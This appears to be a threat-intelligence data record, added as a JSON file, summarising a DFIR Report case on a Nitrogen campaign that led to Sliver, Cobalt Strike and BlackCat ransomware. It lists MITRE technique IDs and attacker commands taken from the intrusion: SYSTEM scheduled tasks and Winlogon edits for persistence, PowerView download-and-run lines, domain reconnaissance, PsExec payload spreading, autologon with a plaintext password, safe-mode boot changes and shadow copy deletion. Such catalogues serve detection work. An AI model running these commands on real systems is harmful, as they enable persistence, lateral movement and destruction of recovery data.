@@ -1,0 +1,358 @@
+{
+ "id": "2024-09-30-dfir-report-nitrogen-campaign-drops-sliver-and-ends-with-blackcat-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Nitrogen Campaign Drops Sliver and Ends With BlackCat Ransomware",
+ "url": "https://thedfirreport.com/2024/09/30/nitrogen-campaign-drops-sliver-and-ends-with-blackcat-ransomware/",
+ "published": "2024-09-30",
+ "summary": "Key Takeaways Contact us today for pricing or a demo! Table of Contents: Case Summary Analysts Initial Access Execution Persistence Privilege Escalation Defense Evasion Credential Access Discovery Lateral Movement Collection Command and Control Exfiltration Impact Timeline Diamond Model Indicators Detections MITRE ATT&CK Case Summary The incident began when a user unknowingly downloaded a malicious version of […]",
+ "techniques": [
+  "T1098",
+  "T1070.001",
+  "T1486",
+  "T1039",
+  "T1574.002",
+  "T1069.002",
+  "T1482",
+  "T1189",
+  "T1055.001",
+  "T1027.013",
+  "T1048",
+  "T1105",
+  "T1490",
+  "T1570",
+  "T1087.001",
+  "T1069.001",
+  "T1003.001",
+  "T1204.002",
+  "T1036",
+  "T1036.005",
+  "T1135",
+  "T1059.001",
+  "T1055",
+  "T1059.006",
+  "T1021.001",
+  "T1018",
+  "T1562.009",
+  "T1053.005",
+  "T1569.002",
+  "T1021.002",
+  "T1071.001",
+  "T1059.003",
+  "T1047",
+  "T1547.004"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr c:\\windows\\adfs\\py\\UpdateEdge.bat /SC ONSTART /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr C:\\Users\\REDACTED\\AppData\\Local\\Notepad\\upedge.bat /SC ONSTART /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr c:\\users\\REDACTED\\appdata\\local\\notepad\\UpdateEdge.bat /SC ONSTART /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr c:\\windows\\adfs\\py\\UpdateEdge.bat /sc MINUTE /mo 720 /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr C:\\Users\\REDACTED\\AppData\\Local\\Notepad\\upedge.bat /sc MINUTE /mo 720 /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /ru SYSTEM /tn \"OneDrive Security Task-S-1-5-21-REDACTED\" /tr c:\\users\\REDACTED\\appdata\\local\\notepad\\UpdateEdge.bat /sc MINUTE /mo 720 /F",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /I 1 /TR C:\\Users\\REDACTED\\AppData\\Local\\Notepad\\UpdateEG.bat /TN UpdateEdge /SC ONIDLE",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /I 1 /TR C:WindowsTempUpdate.exe /TN UpdateEdge /SC ONIDLE",
+   "program": "schtasks.exe",
+   "section": "Scheduled Task"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C reg add \"HKLM\\software\\microsoft\\windows nt\\currentversion\\winlogon\" /v UserInit /t reg_sz /d \"c:\\windows\\system32\\userinit.exe,c:\\users\\[REDACTED]\\appdata\\local\\notepad\\UpdateEdge.bat",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Registry Key"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts",
+   "program": "nltest.exe",
+   "section": "Sliver"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Domain controllers\" /DOMAIN",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"domain admins\" /DOMAIN",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net localgroup Administrators",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group /Domain",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Domain Computers\" /DOMAIN",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://localhost:33121/'); Invoke-FindLocalAdminAccess -Thread 50",
+   "section": "PowerView"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://localhost:54350/'); Get-DomainComputer -OperatingSystem '*server*' -Properties 'name,operatingsystem,operatingsystemversion,lastlogontimestamp,dnshostname' -Ping >> srv.txt",
+   "section": "PowerView"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%windir%\\syswow64\\gpupdate.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C PsExec64.exe -accepteula \\\\<DOMAIN-CONTROLLER-IP> -c -f -d -s up.bat",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user REDACTED JapanNight!128 /domain",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C for /f %a in (pc.txt) do copy /y \\\\<REDACTED>\\c$\\<REDACTED>.exe \\\\%a\\c$\\<REDACTED>.exe",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C PsExec64.exe -accepteula @pc.txt -c -f -d -h 1.bat",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bcdedit /set {default} safeboot network",
+   "program": "bcdedit.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "findstr /C:\"The operation completed successfully.\"",
+   "program": "findstr.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v *a /t REG_SZ /d \"cmd.exe /c C:\\<REDACTED-COMPANY-NAME>.exe\" /f",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultUserName /t REG_SZ /d <REDACTED-DOMAIN-NAME>\\backup2 /f",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword /t REG_SZ /d JapanNight!128 /f",
+   "program": "reg.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v AutoAdminLogon /t REG_SZ /d 1 /f",
+   "program": "reg.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"reg add HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Network\\15991160457623399845550968347370640942 /d Service\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe \"cmd\" /c \"bcdedit /set {current} safeboot network\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"C:\\example.exe --safeboot-instance --access-token REDACTED --prop-arg-safeboot-network \"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"C:\\Windows\\TEMP\\2-REDACTED-51.exe --safeboot-instance --access-token REDACTED --prop-arg-safeboot-network --prop-file \\\"C:\\example.exe\\\"\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"reg delete HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Minimal\\15991160457623399845550968347370640942 /f\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"reg add HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Network\\15991160457623399845550968347370640942 /f\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"sc delete 15991160457623399845550968347370640942\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe \"cmd\" /c \"bcdedit /deletevalue {current} safeboot\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"wmic csproduct get UUID\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"iisreset.exe /stop\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"reg add HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters /v MaxMpxCt /d 65535 /t REG_DWORD /f\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe \"cmd\" /c \"vssadmin.exe Delete Shadows /all /quiet\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"arp -a\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe \"cmd\" /c \"wmic.exe Shadowcopy Delete\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c \"wevtutil.exe el\"",
+   "program": "cmd.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SysWOW64\\cmd.exe \"cmd\" /c wevtutil.exe",
+   "program": "cmd.exe",
+   "section": "Impact"
+  }
+ ]
+}
